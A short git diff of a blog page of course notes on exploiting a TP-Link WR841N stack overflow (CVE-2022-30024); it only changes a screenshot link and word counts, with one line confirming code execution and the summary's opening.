 <p>在 <code>tmp</code> 目录下多了一个 <code>ls.txt</code>，说明代码执行成功了。</p>
-<p><a class="fig" href="https://cdn.nlark.com/yuque/0/2026/png/72015148/1794809928417-2423f593-ad38-4844-952f-ec70d6c46dc4.png" title="点击看大图"><img src="https://cdn.nlark.com/yuque/0/2026/png/72015148/1794809928417-2423f593-ad38-4844-952f-ec70d6c46dc4.png" alt="ls.txt" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../assets/images/产业班课程笔记--逆向与二进制--TP-Link-WR841N_D-v10-固件分析-栈溢出利用/022-510eb611f1.png" title="点击看大图"><img src="../assets/images/产业班课程笔记--逆向与二进制--TP-Link-WR841N_D-v10-固件分析-栈溢出利用/022-510eb611f1.png" alt="ls.txt" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <hr>
 <h3 id="s7">总结</h3>
 <p>本文围绕 <strong>CVE-2022-30024（TP-Link TL-WR841N v10 栈缓冲区溢出）</strong>，完整记录了一次从固件解包到进程内 RCE 验证的漏洞分析过程。核心工作与结论如下：</p>
@@ -784,7 +784,7 @@ wr841n
         <a class="tag" href="../archive.html#tag-REVERSE">REVERSE</a><a class="tag" href="../archive.html#tag-%E8%AF%BE%E5%A0%82%E7%AC%94%E8%AE%B0">课堂笔记</a><a class="tag" href="../archive.html#tag-PWN">PWN</a>
       </div>
 
-      <p class="post-stats"><span><b>21,434</b> 字 · 本文</span><span><b>43</b> 篇 · <b>183,763</b> 字 · 全站</span></p>
+      <p class="post-stats"><span><b>21,766</b> 字 · 本文</span><span><b>43</b> 篇 · <b>184,095</b> 字 · 全站</span></p>
 
     </article>
 
